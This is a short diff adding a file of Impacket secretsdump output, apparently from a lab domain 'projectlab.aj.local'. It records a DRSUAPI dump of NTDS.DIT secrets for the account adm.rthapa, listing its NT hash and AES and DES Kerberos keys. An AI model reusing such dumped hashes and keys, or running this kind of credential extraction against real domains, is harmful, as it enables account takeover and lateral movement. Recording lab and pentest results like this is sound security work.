@@ -1,0 +1,10 @@
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+projectlab.aj.local\adm.rthapa:1124:aad3b435b51404eeaad3b435b51404ee:91dd8f64517640fd5071effb2985fbdf:::
+[*] Kerberos keys grabbed
+projectlab.aj.local\adm.rthapa:aes256-cts-hmac-sha1-96:45864859ce997ff1c1a7582043110610ffdef06ba7c16fb9a3967913e972486c
+projectlab.aj.local\adm.rthapa:aes128-cts-hmac-sha1-96:e28d217a257c47394229f3852850c164
+projectlab.aj.local\adm.rthapa:des-cbc-md5:d3d3f4230d3e0e54
+[*] Cleaning up... 
